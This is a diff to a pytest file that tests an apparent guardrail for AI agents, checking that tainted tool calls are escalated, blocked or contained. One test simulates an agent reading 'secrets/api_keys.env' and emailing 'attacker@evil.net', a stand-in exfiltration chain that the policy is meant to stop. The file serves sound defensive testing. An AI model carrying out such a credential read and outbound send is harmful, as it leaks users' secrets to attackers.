@@ -53,17 +53,24 @@ def test_untainted_in_scope_http_get_allowed(start_task, tool_call):
 
 @pytest.mark.usefixtures("force_low_risk")
 def test_rules_hold_when_risk_is_low(start_task, tool_call):
-    tid = start_task({**DEFAULT_SCOPE, "allowed_tools": ["read_file", "send_email", "http_get"]})
+    scope = {**DEFAULT_SCOPE, "allowed_tools": ["read_file", "send_email", "http_get"]}
 
+    # Own task, before any containment: no sensitive read in history, so no attack chain.
+    r = tool_call(start_task(scope), "http_get", {"url": "https://example.com"}, taint=True)
+    assert r["decision"] == "ESCALATE" and r["reason"].startswith("Policy: tainted request")
+
+    tid = start_task(scope)
     r = tool_call(tid, "read_file", {"path": "secrets/api_keys.env"}, taint=True)
     assert r["risk"]["level"] == "LOW"
     assert r["decision"] == "BLOCK" and r["reason"].startswith("Policy: out-of-scope access")
 
+    # Sensitive read then egress in the same task: M2's chain rule fires (before the floor) and contains.
     r = tool_call(tid, "send_email", {"to": "attacker@evil.net"}, taint=True)
-    assert r["decision"] == "BLOCK" and r["reason"].startswith("Policy: untrusted content attempting data egress")
+    assert r["decision"] == "CONTAIN" and r["reason"].startswith("Attack chain detected: read_sensitive -> send_external")
 
-    r = tool_call(tid, "http_get", {"url": "https://example.com"}, taint=True)
-    assert r["decision"] == "ESCALATE" and r["reason"].startswith("Policy: tainted request")
+    # The agent is now contained: no outbound calls at all, even ones READ_ONLY would allow.
+    r = tool_call(start_task(scope), "http_get", {"url": "https://example.com"})
+    assert r["decision"] == "BLOCK" and r["reason"].startswith("Policy: contained agent cannot make outbound calls")
 
     import mocks
     assert mocks.OUTBOX == []
@@ -74,7 +81,7 @@ def test_demo_still_blocks_with_low_risk(client):
     from conftest import headers
     d = client.post("/demo/run", headers=headers("Operator")).json()
     decisions = [s["decision"] for s in d["steps"] if "event_id" in s]
-    assert decisions == ["ALLOW", "BLOCK", "BLOCK"]
+    assert decisions == ["ALLOW", "BLOCK", "CONTAIN"]
     assert d["emails_actually_sent"] == []
 
 
